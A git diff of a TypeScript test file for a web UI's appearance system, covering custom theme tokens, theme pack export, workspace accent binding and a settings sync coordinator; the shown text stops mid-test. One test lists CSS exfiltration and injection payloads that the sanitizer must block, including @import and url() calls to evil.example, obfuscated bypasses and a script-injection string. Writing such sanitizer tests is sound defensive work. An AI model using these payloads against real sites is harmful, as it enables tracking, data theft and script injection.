@@ -8,6 +8,10 @@ import path from 'node:path';
 import test from 'node:test';
 import zlib from 'node:zlib';
 import express from 'express';
+import React from 'react';
+import { renderToStaticMarkup } from 'react-dom/server';
+import ReactMarkdown from 'react-markdown';
+import remarkGfm from 'remark-gfm';
 import { createServer as createViteServer, loadConfigFromFile } from 'vite';
 import { WebSocket, WebSocketServer } from 'ws';
 import { api, ApiError } from '../client/lib/api.js';
@@ -22,13 +26,25 @@ import {
   computeCtrlLeftAcrossNewline,
   extractSessionUserHistory,
   INITIAL_COMPOSER_HISTORY_STATE,
+  INITIAL_COMPOSER_LAYOUT_STATE,
   isCaretOnFirstLine,
   isCaretOnLastLine,
   mergeSessionUserHistory,
+  resolveComposerLayoutState,
   resolveComposerSessionSwitch,
   stepComposerHistory,
 } from '../client/lib/composerKeys.js';
 import { buildElicitationContent } from '../client/lib/elicitation.js';
+import {
+  parseShieldsBadge,
+  rehypeSafeHtml,
+  sanitizeHtmlElementProperties,
+  sanitizeSafeHtmlUrl,
+  transformSafeHtmlTree,
+  type HastElementNode,
+  type HastRootNode,
+  type SimpleDomNodeLike,
+} from '../client/lib/markdownSafeHtml.js';
 import {
   formatToolCardTitle,
   isCaseInsensitiveWorkspace,
@@ -96,13 +112,17 @@ import {
   applySessionRunSync,
   clearSessionUnread,
   createInitialSessionActivity,
+  filterSessionsForWorkspaceScope,
+  isSameWorkspacePath,
   markSessionLocallyRunning,
   MAX_STORED_UNREAD_SESSIONS,
   readStoredUnreadSessions,
   removeStoredSessionUnread,
+  resolveVisibleSessions,
   syncUnreadFromStorage,
   UNREAD_SESSIONS_STORAGE_KEY,
   writeStoredUnreadSessions,
+  type SessionsListScope,
 } from '../client/lib/sessionActivity.js';
 import {
   applySessionDelta,
@@ -114,19 +134,56 @@ import {
   shouldApplyRunningFromPromptAck,
   type ClientSessionSnapshot,
 } from '../client/lib/sessionWindow.js';
+import {
+  AppearanceSyncCoordinator,
+  applyWorkspaceAccentBinding,
+  buildCssPreviewConfirmSaveInput,
+  buildCustomTokensCss,
+  buildRemoveWorkspaceAccentUpdater,
+  createNextCssPreviewState,
+  executeAppearanceRefresh,
+  executeAppearanceSave,
+  formatWorkspaceAccentDisplay,
+  isSafeThemeMode,
+  migrateLegacyWorkspaceAccents,
+  parseAppearanceThemePack,
+  parseLocalAppearancePrefs,
+  readCachedAppearanceState,
+  resolveAppearanceSaveInput,
+  resolveEffectiveAccent,
+  resolveEffectiveDark,
+  resolveWorkspaceAccentBindingKey,
+  resolveWorkspaceAccentRemovalTarget,
+  serializeAppearanceThemePack,
+  shouldAutoMigrateLegacyWorkspaceAccents,
+  writeCachedAppearanceConfig,
+  type AppearanceSyncHost,
+} from '../client/lib/theme.js';
 import { extractTurnChangedFiles, isCompletedMutatingTool } from '../client/lib/turnChanges.js';
 import {
+  cloneAppearanceConfig,
+  DEFAULT_APPEARANCE_CONFIG,
   DEFAULT_PROMPT_SNIPPETS,
+  MAX_CUSTOM_CSS_BYTES,
   MAX_PROMPT_SNIPPETS,
   MAX_PROMPT_SNIPPETS_IMPORT_BYTES,
   SessionStateVersionTracker,
+  validateAppearanceConfigInput,
+  validateCustomCssSecurity,
+  type AppearanceConfig,
   type ChatBlock,
   type ChatMessage,
   type PromptSnippet,
   type SessionMessagesPage,
+  type SessionSummary,
   type ToolCallItem,
 } from '../shared/protocol.js';
 import type { AcpClient } from '../server/acp-client.js';
+import {
+  APPEARANCE_FILE_NAME,
+  AppearanceStore,
+  AppearanceStoreError,
+} from '../server/appearance-store.js';
 import {
   AuthService,
   formatClientLogMeta,
@@ -5920,4 +5977,2262 @@ test('R42-01, R42-02 & R43-01: auto-migration preserves pending local snippets o
     hOffline404.state.snippets.map((s) => s.title),
     ['Local A', 'Local B']
   );
+});
+
+test('P2-5: appearance validation, CSS security sanitizer, token compiler, theme pack JSON, safe mode & sync coordinator', async () => {
+  // 1. Custom CSS security sanitizer allows legitimate CSS & blocks all exfil / obfuscated bypass attempts
+  const safeCss = `
+    /* theme tweak (comment mentioning url(https://ignored.example) is harmless) */
+    html[data-agent-running="true"] .agy-topbar {
+      border-bottom-color: var(--agy-accent);
+      background-image: url("data:image/png;base64,iVBORw0KGgoAAAANSUhEUgAAAAEAAAABCAQAAAC1HAwCAAAAC0lEQVR42mNk+A8AAQUBAScY42YAAAAASUVORK5CYII=");
+      clip-path: url(#safe-clip-1);
+    }
+    .agy-topbar::after {
+      content: "/* safe literal string */";
+    }
+  `;
+  const okCss = validateCustomCssSecurity(safeCss);
+  assert.equal(okCss.ok, true);
+
+  const blockedCssCases = [
+    '@import url("https://evil.example/a.css");',
+    '@\\69 mport "https://evil.example/a.css";',
+    '@im/*split*/port "https://evil.example/a.css";',
+    // R44-01: string-aware lexical bypass vectors (fake comment opener in quotes, /*...*/ inside url())
+    '@charset "/*"; @import "/theme.css?bypass";',
+    '.a { content: "/*"; } @import "/evil.css";',
+    '.agy-app-shell { background-image: url("/*/../api/config?bypass=*/#x"); }',
+    '.agy-app-shell { background-image: url(/*/../api/config?bypass=*/#x); }',
+    '\\/\\* @import "/evil.css"; \\*\\/',
+    'body { content: "unclosed; } @import "/evil.css";',
+    'body { content: "line1\nline2"; }',
+    'body { background: url("#x)https://evil.example/a.png"); }',
+    'body { background: url(#x\\29 https://evil.example/a.png); }',
+    'body { background: src("https://evil.example/a.png"); }',
+    'body { background: url(https://evil.example/track.png); }',
+    'body { background: u\\72 l("https://evil.example/track.png"); }',
+    'body { background: u/*x*/rl(//evil.example/track.png); }',
+    'body { background: url(/api/status); }',
+    'body { background: url(data:text/html;base64,PHNjcmlwdD4=); }',
+    'body { background: url(data:image/svg+xml;base64,PHN2Zz4=); }',
+    'body { background: image-set("https://evil.example/x.png" 1x); }',
+    'body { width: expression(alert(1)); }',
+    'body { behavior: url(x.htc); }',
+    'body { color: red; } </style><script>alert(1)</script>',
+    'body { color: red; } <\\/st\\79 le>',
+    'body { background: url(unclosed; }',
+    'body { color: red;\0 }',
+  ];
+  for (const sample of blockedCssCases) {
+    const res = validateCustomCssSecurity(sample);
+    assert.equal(res.ok, false, `Expected CSS sanitizer to reject: ${sample}`);
+  }
+
+  // > 64 KiB CSS rejected with 413
+  const hugeCss = `.x { color: red; } /* ${'a'.repeat(MAX_CUSTOM_CSS_BYTES)} */`;
+  const hugeRes = validateCustomCssSecurity(hugeCss);
+  assert.equal(hugeRes.ok, false);
+  if (!hugeRes.ok) assert.equal(hugeRes.status, 413);
+
+  // 2. Strict AppearanceConfig validation & CustomThemeTokens compiler
+  const validConfig = validateAppearanceConfigInput({
+    preset: 'paper',
+    accent: 'emerald',
+    chatLayout: 'stream',
+    ambientGlow: true,
+    viewTransition: false,
+    workspaceAccents: { 'agy-webui': 'amber' },
+    customTokens: {
+      light: { bg: '#fbf1c7', surface: '#f2e5bc', accent: '#b57614' },
+      dark: { bg: '#1d2021', surface: '#282828', surfaceAlt: '#3c3836', border: '#504945', accent: '#d79921' },
+      radius: '10px',
+      fontSans: '"Inter", sans-serif',
+    },
+    customCss: '.agy-topbar { letter-spacing: 0.01em; }',
+    customCssEnabled: true,
+  });
+  assert.equal(validConfig.ok, true);
+  if (validConfig.ok) {
+    const compiled = buildCustomTokensCss(validConfig.config.customTokens);
+    // R44-05: selectors must outrank html.dark[data-theme-preset="..."] (0,2,1) & aura .agy-topbar (0,3,1)
+    assert.ok(compiled.includes('html[data-theme-preset][data-accent] {'));
+    assert.ok(compiled.includes('--radius-2xl: 10px;'));
+    assert.ok(compiled.includes('--radius-lg: 10px;'));
+    assert.ok(compiled.includes('html:not(.dark)[data-theme-preset][data-accent] {'));
+    assert.ok(compiled.includes('html.dark[data-theme-preset][data-accent] {'));
+    assert.ok(compiled.includes('--color-slate-50: #fbf1c7;'));
+    assert.ok(compiled.includes('--color-slate-950: #1d2021;'));
+    assert.ok(compiled.includes('--color-slate-800: #3c3836;'));
+    assert.ok(compiled.includes('--color-slate-700: #504945;'));
+    assert.ok(compiled.includes('--color-indigo-400: #d79921;'));
+    assert.ok(compiled.includes('--color-indigo-700: #d79921;'));
+    assert.equal(compiled.includes('--color-slate-800: #504945;'), false);
+    assert.ok(compiled.includes('html.dark[data-theme-preset][data-accent] .agy-topbar'));
+
+    // R44-06: compact/large font-size must directly override .agy-md (beating parent Tailwind text-sm)
+    const indexCss = await fs.readFile(path.resolve('client/index.css'), 'utf8');
+    assert.match(indexCss, /html\[data-font-size="compact"\]\s+\.agy-md\s*\{[^}]*font-size:\s*0\.84rem;/);
+    assert.match(indexCss, /html\[data-font-size="large"\]\s+\.agy-md\s*\{[^}]*font-size:\s*1rem;/);
+
+    // JSON Theme Pack round-trip
+    const exported = serializeAppearanceThemePack(validConfig.config, 'My Gruvbox');
+    const reimported = parseAppearanceThemePack(exported);
+    assert.equal(reimported.ok, true);
+    if (reimported.ok) {
+      assert.equal(reimported.name, 'My Gruvbox');
+      assert.deepEqual(reimported.config, validConfig.config);
+    }
+  }
+
+  assert.equal(validateAppearanceConfigInput({ preset: 'unknown' }).ok, false);
+  assert.equal(validateAppearanceConfigInput({ customTokens: { dark: { bg: 'url(https://evil)' } } }).ok, false);
+  assert.equal(validateAppearanceConfigInput({ customTokens: { dark: { bg: '#fff; color: red' } } }).ok, false);
+  assert.equal(validateAppearanceConfigInput({ customTokens: { radius: '10px; background: red' } }).ok, false);
+  assert.equal(validateAppearanceConfigInput({ customTokens: { fontSans: 'Arial; }' } }).ok, false);
+
+  // 3. Local appearance legacy migration, workspace accent resolution & safe mode URL detection
+  assert.deepEqual(parseLocalAppearancePrefs(null, 'light'), {
+    colorMode: 'light',
+    fontSize: 'normal',
+    contentWidth: 'standard',
+  });
+  assert.equal(resolveEffectiveDark('system', true), true);
+  assert.equal(resolveEffectiveDark('system', false), false);
+  assert.equal(
+    resolveEffectiveAccent({ accent: 'indigo', workspaceAccents: { 'agy-webui': 'emerald' } }, 'agy-webui'),
+    'emerald'
+  );
+  assert.equal(
+    resolveEffectiveAccent({ accent: 'indigo', workspaceAccents: { 'agy-webui': 'emerald' } }, 'other-repo'),
+    'indigo'
+  );
+
+  // R49-04: Same-name workspaces (D:/A/web & D:/B/web) MUST bind/switch/unbind independently by stable ID,
+  // and legacy basename bindings only resolve/auto-migrate when uniquely matched
+  const wsA = { id: 'ws-a11111111111', name: 'web', path: 'D:/A/web' };
+  const wsB = { id: 'ws-b22222222222', name: 'web', path: 'D:/B/web' };
+  const wsUnique = { id: 'ws-u33333333333', name: 'agy-webui', path: 'D:/Demo/agy-webui' };
+  const multiWs = [wsA, wsB, wsUnique];
+
+  let wsMap = applyWorkspaceAccentBinding({}, wsA, 'rose', multiWs);
+  assert.deepEqual(wsMap, { [wsA.id]: 'rose' });
+  assert.equal(resolveEffectiveAccent({ accent: 'indigo', workspaceAccents: wsMap }, wsA, multiWs), 'rose');
+  assert.equal(resolveEffectiveAccent({ accent: 'indigo', workspaceAccents: wsMap }, wsB, multiWs), 'indigo');
+
+  wsMap = applyWorkspaceAccentBinding(wsMap, wsB, 'amber', multiWs);
+  assert.deepEqual(wsMap, { [wsA.id]: 'rose', [wsB.id]: 'amber' });
+  assert.equal(resolveEffectiveAccent({ accent: 'indigo', workspaceAccents: wsMap }, wsA, multiWs), 'rose');
+  assert.equal(resolveEffectiveAccent({ accent: 'indigo', workspaceAccents: wsMap }, wsB, multiWs), 'amber');
+
+  // Unbinding wsA preserves wsB's independent binding
+  wsMap = applyWorkspaceAccentBinding(wsMap, wsA, 'default', multiWs);
+  assert.deepEqual(wsMap, { [wsB.id]: 'amber' });
+  assert.equal(resolveEffectiveAccent({ accent: 'indigo', workspaceAccents: wsMap }, wsA, multiWs), 'indigo');
+  assert.equal(resolveEffectiveAccent({ accent: 'indigo', workspaceAccents: wsMap }, wsB, multiWs), 'amber');
+
+  // Display helper disambiguates same-name workspaces via parent segment
+  assert.deepEqual(formatWorkspaceAccentDisplay(wsA.id, multiWs), { label: 'A/web', title: 'D:/A/web' });
+  assert.deepEqual(formatWorkspaceAccentDisplay(wsB.id, multiWs), { label: 'B/web', title: 'D:/B/web' });
+  assert.deepEqual(formatWorkspaceAccentDisplay(wsUnique.id, multiWs), {
+    label: 'agy-webui',
+    title: 'D:/Demo/agy-webui',
+  });
+
+  // Legacy basename fallback & migration: unique "agy-webui" matches & migrates; ambiguous "web" does NOT
+  const legacyMap = { 'agy-webui': 'emerald' as const, web: 'cyan' as const };
+  assert.equal(resolveWorkspaceAccentBindingKey(legacyMap, wsUnique, multiWs), 'agy-webui');
+  assert.equal(resolveEffectiveAccent({ accent: 'indigo', workspaceAccents: legacyMap }, wsUnique, multiWs), 'emerald');
+  assert.equal(resolveWorkspaceAccentBindingKey(legacyMap, wsA, multiWs), null);
+  assert.equal(resolveEffectiveAccent({ accent: 'indigo', workspaceAccents: legacyMap }, wsA, multiWs), 'indigo');
+  assert.equal(resolveEffectiveAccent({ accent: 'indigo', workspaceAccents: legacyMap }, wsB, multiWs), 'indigo');
+  const migrated = migrateLegacyWorkspaceAccents(legacyMap, multiWs);
+  assert.equal(migrated.changed, true);
+  assert.deepEqual(migrated.workspaceAccents, { [wsUnique.id]: 'emerald', web: 'cyan' });
+  // Second migration pass is a clean no-op
+  assert.equal(migrateLegacyWorkspaceAccents(migrated.workspaceAccents, multiWs).changed, false);
+
+  assert.equal(isSafeThemeMode('?safe-theme=1'), true);
+  assert.equal(isSafeThemeMode('?foo=bar&reset-theme=1'), true);
+  assert.equal(isSafeThemeMode('?foo=bar'), false);
+
+  // 4. AppearanceSyncCoordinator single-writer lock & 404 pendingSync migration
+  const backing = new Map<string, string>();
+  const storage: Pick<Storage, 'getItem' | 'setItem'> = {
+    getItem: (k) => backing.get(k) ?? null,
+    setItem: (k, v) => {
+      backing.set(k, v);
+    },
+  };
+  const coord = new AppearanceSyncCoordinator();
+  const state = {
+    config: cloneAppearanceConfig(DEFAULT_APPEARANCE_CONFIG),
+    pendingSync: false,
+    synced: false,
+  };
+  let serverCfg = cloneAppearanceConfig(DEFAULT_APPEARANCE_CONFIG);
+  let serverIsDefault = true;
+  let serverOffline = true;
+  const host: AppearanceSyncHost = {
+    coordinator: coord,
+    getAppearance: async () => {
+      if (serverOffline) throw new ApiError('Not Found', 404);
+      return { config: cloneAppearanceConfig(serverCfg), updatedAt: serverIsDefault ? null : '2026-12-12T14:00:00Z', isDefault: serverIsDefault };
+    },
+    saveAppearance: async (next) => {
+      if (serverOffline) throw new ApiError('Not Found', 404);
+      serverCfg = cloneAppearanceConfig(next);
+      serverIsDefault = false;
+      return { config: cloneAppearanceConfig(serverCfg), updatedAt: '2026-12-12T14:00:01Z', isDefault: false };
+    },
+    readLocalState: () => readCachedAppearanceState(storage),
+    getCurrentState: () => ({ config: state.config, pendingSync: state.pendingSync }),
+    commitSynced: (next) => {
+      state.config = next;
+      state.pendingSync = false;
+      state.synced = true;
+      writeCachedAppearanceConfig(next, storage, { pendingSync: false });
+    },
+    commitLocalFallback: (next) => {
+      state.config = next;
+      state.pendingSync = true;
+      state.synced = false;
+      writeCachedAppearanceConfig(next, storage, { pendingSync: true });
+    },
+    markUnsynced: (preservePending = false) => {
+      if (preservePending) state.pendingSync = true;
+      state.synced = false;
+    },
+    onUnauthorized: () => {},
+    getErrorStatus: (err) => (err instanceof ApiError ? err.status : null),
+  };
+
+  // Offline 404 save stores locally with pendingSync: true
+  const customOffline = cloneAppearanceConfig(DEFAULT_APPEARANCE_CONFIG);
+  customOffline.preset = 'oled';
+  customOffline.accent = 'rose';
+  const offlineRes = await executeAppearanceSave(host, customOffline);
+  assert.equal(offlineRes.ok, true);
+  assert.equal(offlineRes.localOnly, true);
+  assert.equal(state.pendingSync, true);
+  assert.equal(readCachedAppearanceState(storage).pendingSync, true);
+
+  // Server upgrades with default config -> refresh auto-migrates local oled/rose config to server
+  serverOffline = false;
+  await executeAppearanceRefresh(host);
+  assert.equal(state.synced, true);
+  assert.equal(state.pendingSync, false);
+  assert.equal(serverCfg.preset, 'oled');
+  assert.equal(serverCfg.accent, 'rose');
+
+  // R44-04: pendingSync local changes MUST still push on refresh even when server already holds non-default config
+  serverOffline = true;
+  const offlineOverride = cloneAppearanceConfig(DEFAULT_APPEARANCE_CONFIG);
+  offlineOverride.preset = 'oled';
+  offlineOverride.accent = 'cyan';
+  const offlineRes2 = await executeAppearanceSave(host, offlineOverride);
+  assert.equal(offlineRes2.ok, true);
+  assert.equal(offlineRes2.localOnly, true);
+  assert.equal(state.pendingSync, true);
+
+  serverOffline = false;
+  serverCfg = { ...cloneAppearanceConfig(DEFAULT_APPEARANCE_CONFIG), preset: 'paper', accent: 'amber' };
+  serverIsDefault = false;
+
+  // Transient 500 during push must keep local oled/cyan and pendingSync=true instead of discarding to server paper
+  let failPushStatus: number | null = 500;
+  const guardedPushHost: AppearanceSyncHost = {
+    ...host,
+    saveAppearance: async (next) => {
+      if (failPushStatus !== null) throw new ApiError(`err ${failPushStatus}`, failPushStatus);
+      return host.saveAppearance(next);
+    },
+  };
+  await executeAppearanceRefresh(guardedPushHost);
+  assert.equal(state.config.preset, 'oled');
+  assert.equal(state.pendingSync, true);
+  assert.equal(state.synced, false);
+  assert.equal(serverCfg.preset, 'paper');
+
+  // When server accepts PUT, refresh pushes local oled/cyan over non-default server paper
+  failPushStatus = null;
+  await executeAppearanceRefresh(guardedPushHost);
+  assert.equal(state.config.preset, 'oled');
+  assert.equal(state.config.accent, 'cyan');
+  assert.equal(state.pendingSync, false);
+  assert.equal(state.synced, true);
+  assert.equal(serverCfg.preset, 'oled');
+  assert.equal(serverCfg.accent, 'cyan');
+
+  // Permanent 400 validation error during push adopts server config so client does not wedge forever
+  state.config = { ...cloneAppearanceConfig(DEFAULT_APPEARANCE_CONFIG), preset: 'terminal' };
+  state.pendingSync = true;
+  writeCachedAppearanceConfig(state.config, storage, { pendingSync: true });
+  serverCfg = { ...cloneAppearanceConfig(DEFAULT_APPEARANCE_CONFIG), preset: 'paper', accent: 'emerald' };
+  serverIsDefault = false;
+  failPushStatus = 400;
+  await executeAppearanceRefresh(guardedPushHost);
+  assert.equal(state.config.preset, 'paper');
+  assert.equal(state.pendingSync, false);
+  assert.equal(state.synced, true);
+
+  // R44-02: Non-optimistic save (Custom CSS preview confirm) must NOT mutate formal state/cache on PUT 500
+  let optimisticCalled = false;
+  let markUnsyncedCalled = false;
+  const previewBaseConfig = cloneAppearanceConfig(state.config);
+  const failedPreviewConfig = cloneAppearanceConfig(state.config);
+  failedPreviewConfig.customCss = '.agy-topbar { opacity: 0.5; }';
+  failedPreviewConfig.customCssEnabled = true;
+  const nonOptimisticHost: AppearanceSyncHost = {
+    ...host,
+    coordinator: new AppearanceSyncCoordinator(),
+    commitOptimistic: (next) => {
+      optimisticCalled = true;
+      state.config = next;
+      state.pendingSync = true;
+      writeCachedAppearanceConfig(next, storage, { pendingSync: true });
+    },
+    markUnsynced: (preservePending = false) => {
+      markUnsyncedCalled = true;
+      if (preservePending) state.pendingSync = true;
+      state.synced = false;
+    },
+    saveAppearance: async () => {
+      throw new ApiError('Internal Server Error', 500);
+    },
+  };
+  const failedPreviewRes = await executeAppearanceSave(nonOptimisticHost, failedPreviewConfig, { optimistic: false });
+  assert.equal(failedPreviewRes.ok, false);
+  assert.equal(optimisticCalled, false);
+  assert.equal(markUnsyncedCalled, false);
+  assert.deepEqual(state.config, previewBaseConfig);
+  assert.equal(state.pendingSync, false);
+  assert.deepEqual(readCachedAppearanceState(storage).config, previewBaseConfig);
+  assert.equal(readCachedAppearanceState(storage).pendingSync, false);
+
+  // When PUT succeeds in non-optimistic mode, formal state & storage commit cleanly
+  const okPreviewRes = await executeAppearanceSave(
+    { ...nonOptimisticHost, saveAppearance: host.saveAppearance },
+    failedPreviewConfig,
+    { optimistic: false }
+  );
+  assert.equal(okPreviewRes.ok, true);
+  assert.equal(optimisticCalled, false);
+  assert.equal(state.config.customCssEnabled, true);
+  assert.equal(state.config.customCss, '.agy-topbar { opacity: 0.5; }');
+  assert.equal(state.pendingSync, false);
+
+  // R44-02 & R44-03: App.tsx confirms preview non-optimistically and restores safeThemeMode on rollback
+  const appSource = await fs.readFile(path.resolve('client/App.tsx'), 'utf8');
+  assert.ok(appSource.includes('saveUiAppearance(saveInput, { optimistic: false })'));
+  assert.ok(appSource.includes('restoreSafeMode'));
+  assert.ok(appSource.includes('if (target?.restoreSafeMode)'));
+  // R45-01: TopBar quick preset/accent handlers must use functional updaters instead of cloning stale ui.appearanceConfig
+  assert.ok(appSource.includes('handleSaveAppearanceConfig((base) => ({ ...base, preset }), origin)'));
+  assert.ok(appSource.includes('handleSaveAppearanceConfig((base) => ({ ...base, accent }), origin)'));
+  // R46-02: 10s rollback timer must be anchored to fixed deadlineMs & id (not re-armed on partial config edits)
+  assert.ok(appSource.includes('createNextCssPreviewState('));
+  assert.ok(appSource.includes('pendingPreviewDeadlineMs'));
+  assert.equal(
+    /useEffect\(\(\) => \{\s*if \(!pendingCssPreview \|\| confirmingCssPreview\)/.test(appSource),
+    false,
+    'Rollback timer effect must not depend on whole pendingCssPreview object'
+  );
+  // R46-03: Full replace / Pause CSS / Clear CSS must terminate unconfirmed preview & restore safeThemeMode
+  assert.ok(appSource.includes('shouldEndPreview'));
+  assert.ok(appSource.includes('revertPendingCssPreview(pendingCssPreview)'));
+  // R47-02: App.tsx passes cssConfirming to AppearanceModal and refuses overlapping previews while confirming
+  assert.ok(appSource.includes('cssConfirming={confirmingCssPreview}'));
+  assert.ok(appSource.includes('confirmingCssPreviewRef.current'));
+  const modalSource = await fs.readFile(path.resolve('client/components/AppearanceModal.tsx'), 'utf8');
+  assert.ok(modalSource.includes('{ endCssPreview: true }'));
+  assert.ok(modalSource.includes('{ replaceAll: true }'));
+  assert.ok(modalSource.includes('disabled={saving || cssConfirming || !cssDraftCheck.ok}'));
+  assert.ok(modalSource.includes('disabled={saving || cssConfirming || !packText.trim()}'));
+
+  // R45-01: Interleaving CSS preview confirm (optimistic: false) with concurrent partial edits (accent/preset)
+  // Path A: PUT #1 succeeds -> queued accent + preset updaters rebase onto confirmed CSS (neither CSS nor accent/preset lost)
+  const r45Initial = cloneAppearanceConfig(DEFAULT_APPEARANCE_CONFIG);
+  const r45Css = '.agy-composer { outline: 7px solid red; }';
+  const r45State = {
+    config: cloneAppearanceConfig(r45Initial),
+    pendingSync: false,
+    synced: true,
+  };
+  let r45Server = cloneAppearanceConfig(r45Initial);
+  const r45Backing = new Map<string, string>();
+  const r45Storage: Pick<Storage, 'getItem' | 'setItem'> = {
+    getItem: (k) => r45Backing.get(k) ?? null,
+    setItem: (k, v) => {
+      r45Backing.set(k, v);
+    },
+  };
+  writeCachedAppearanceConfig(r45Initial, r45Storage, { pendingSync: false });
+
+  const r45Payloads: AppearanceConfig[] = [];
+  let r45ActivePuts = 0;
+  let r45MaxConcurrentPuts = 0;
+  let r45Put1Entered: (() => void) | null = null;
+  let r45ReleasePut1: (() => void) | null = null;
+  let r45Put1ShouldFailStatus: number | null = null;
+  let r45PutCallCount = 0;
+  const makeR45Put1Started = () =>
+    new Promise<void>((resolve) => {
+      r45Put1Entered = resolve;
+    });
+
+  const r45Host: AppearanceSyncHost = {
+    coordinator: new AppearanceSyncCoordinator(),
+    getAppearance: async () => ({
+      config: cloneAppearanceConfig(r45Server),
+      updatedAt: '2026-12-13T06:00:00Z',
+      isDefault: false,
+    }),
+    saveAppearance: async (next) => {
+      r45PutCallCount += 1;
+      const callIdx = r45PutCallCount;
+      r45ActivePuts += 1;
+      r45MaxConcurrentPuts = Math.max(r45MaxConcurrentPuts, r45ActivePuts);
+      r45Payloads.push(cloneAppearanceConfig(next));
+      try {
+        if (callIdx === 1) {
+          r45Put1Entered?.();
+          await new Promise<void>((resolve) => {
+            r45ReleasePut1 = resolve;
+          });
+          if (r45Put1ShouldFailStatus !== null) {
+            throw new ApiError(`err ${r45Put1ShouldFailStatus}`, r45Put1ShouldFailStatus);
+          }
+        }
+        r45Server = cloneAppearanceConfig(next);
+        return { config: cloneAppearanceConfig(r45Server), updatedAt: '2026-12-13T06:00:01Z', isDefault: false };
+      } finally {
+        r45ActivePuts -= 1;
+      }
+    },
+    readLocalState: () => readCachedAppearanceState(r45Storage),
+    getCurrentState: () => ({ config: r45State.config, pendingSync: r45State.pendingSync }),
+    commitOptimistic: (next) => {
+      r45State.config = cloneAppearanceConfig(next);
+      r45State.pendingSync = true;
+      writeCachedAppearanceConfig(next, r45Storage, { pendingSync: true });
+    },
+    commitSynced: (next) => {
+      r45State.config = cloneAppearanceConfig(next);
+      r45State.pendingSync = false;
+      r45State.synced = true;
+      writeCachedAppearanceConfig(next, r45Storage, { pendingSync: false });
+    },
+    commitLocalFallback: (next) => {
+      r45State.config = cloneAppearanceConfig(next);
+      r45State.pendingSync = true;
+      r45State.synced = false;
+      writeCachedAppearanceConfig(next, r45Storage, { pendingSync: true });
+    },
+    markUnsynced: (preservePending = false) => {
+      if (preservePending) r45State.pendingSync = true;
+      r45State.synced = false;
+    },
+    onUnauthorized: () => {},
+    getErrorStatus: (err) => (err instanceof ApiError ? err.status : null),
+  };
+
+  const r45CssConfirmCfg = cloneAppearanceConfig(r45Initial);
+  r45CssConfirmCfg.customCss = r45Css;
+  r45CssConfirmCfg.customCssEnabled = true;
+
+  let put1Started = makeR45Put1Started();
+  const confirmP1 = executeAppearanceSave(r45Host, r45CssConfirmCfg, { optimistic: false });
+  await put1Started;
+  // Unconfirmed CSS must not leak into formal cache while PUT #1 is in flight
+  assert.equal(r45State.config.customCssEnabled, false);
+  assert.equal(readCachedAppearanceState(r45Storage).config.customCssEnabled, false);
+
+  // User clicks TopBar accent ('rose') and preset ('paper') while CSS confirm PUT #1 is pending
+  const accentP2 = executeAppearanceSave(r45Host, (base) => ({ ...base, accent: 'rose' }));
+  const presetP3 = executeAppearanceSave(r45Host, (base) => ({ ...base, preset: 'paper' }));
+  // Optimistic local state reflects accent/preset without leaking unconfirmed CSS yet
+  assert.equal(r45State.config.accent, 'rose');
+  assert.equal(r45State.config.preset, 'paper');
+  assert.equal(r45State.config.customCssEnabled, false);
+
+  r45ReleasePut1!();
+  const [resConfirm1, resAccent2, resPreset3] = await Promise.all([confirmP1, accentP2, presetP3]);
+  assert.equal(resConfirm1.ok, true);
+  assert.equal(resAccent2.ok, true);
+  assert.equal(resPreset3.ok, true);
+  assert.equal(r45MaxConcurrentPuts, 1);
+  assert.equal(r45Payloads.length, 2);
+  assert.equal(r45Payloads[0].customCss, r45Css);
+  assert.equal(r45Payloads[0].customCssEnabled, true);
+  // PUT #2 MUST preserve the newly confirmed CSS alongside rose + paper
+  assert.equal(r45Payloads[1].accent, 'rose');
+  assert.equal(r45Payloads[1].preset, 'paper');
+  assert.equal(r45Payloads[1].customCss, r45Css);
+  assert.equal(r45Payloads[1].customCssEnabled, true);
+  assert.equal(r45Server.accent, 'rose');
+  assert.equal(r45Server.preset, 'paper');
+  assert.equal(r45Server.customCss, r45Css);
+  assert.equal(r45Server.customCssEnabled, true);
+  assert.equal(r45State.config.customCss, r45Css);
+  assert.equal(r45State.config.accent, 'rose');
+  assert.equal(r45State.pendingSync, false);
+  assert.equal(r45State.synced, true);
+  assert.equal(readCachedAppearanceState(r45Storage).config.customCss, r45Css);
+  assert.equal(readCachedAppearanceState(r45Storage).config.accent, 'rose');
+  assert.equal(readCachedAppearanceState(r45Storage).pendingSync, false);
+
+  // Path B: CSS confirm PUT #1 FAILS (500) while accent ('emerald') is queued ->
+  // failed CSS MUST NOT be applied, while emerald still saves cleanly onto pre-preview base
+  r45State.config = cloneAppearanceConfig(r45Initial);
+  r45State.pendingSync = false;
+  r45State.synced = true;
+  r45Server = cloneAppearanceConfig(r45Initial);
+  writeCachedAppearanceConfig(r45Initial, r45Storage, { pendingSync: false });
+  r45Payloads.length = 0;
+  r45PutCallCount = 0;
+  r45Put1ShouldFailStatus = 500;
+  put1Started = makeR45Put1Started();
+
+  const failConfirmP1 = executeAppearanceSave(r45Host, r45CssConfirmCfg, { optimistic: false });
+  await put1Started;
+  const followAccentP2 = executeAppearanceSave(r45Host, (base) => ({ ...base, accent: 'emerald' }));
+  r45ReleasePut1!();
+  const [failRes1, followRes2] = await Promise.all([failConfirmP1, followAccentP2]);
+  assert.equal(failRes1.ok, false);
+  assert.equal(followRes2.ok, true);
+  assert.equal(r45Payloads.length, 2);
+  assert.equal(r45Payloads[1].accent, 'emerald');
+  assert.equal(r45Payloads[1].customCss, '');
+  assert.equal(r45Payloads[1].customCssEnabled, false);
+  assert.equal(r45Server.accent, 'emerald');
+  assert.equal(r45Server.customCss, '');
+  assert.equal(r45Server.customCssEnabled, false);
+  assert.equal(r45State.config.accent, 'emerald');
+  assert.equal(r45State.config.customCss, '');
+  assert.equal(r45State.config.customCssEnabled, false);
+  assert.equal(readCachedAppearanceState(r45Storage).config.customCssEnabled, false);
+  assert.equal(readCachedAppearanceState(r45Storage).pendingSync, false);
+
+  // Path C: CSS confirm PUT #1 hits legacy 404 while accent ('cyan') is queued ->
+  // local fallback preserves BOTH confirmed CSS and cyan with pendingSync=true
+  r45State.config = cloneAppearanceConfig(r45Initial);
+  r45State.pendingSync = false;
+  r45State.synced = true;
+  writeCachedAppearanceConfig(r45Initial, r45Storage, { pendingSync: false });
+  r45Payloads.length = 0;
+  r45PutCallCount = 0;
+  r45Put1ShouldFailStatus = 404;
+  put1Started = makeR45Put1Started();
+
+  const legacyConfirmP1 = executeAppearanceSave(r45Host, r45CssConfirmCfg, { optimistic: false });
+  await put1Started;
+  const legacyAccentP2 = executeAppearanceSave(r45Host, (base) => ({ ...base, accent: 'cyan' }));
+  r45ReleasePut1!();
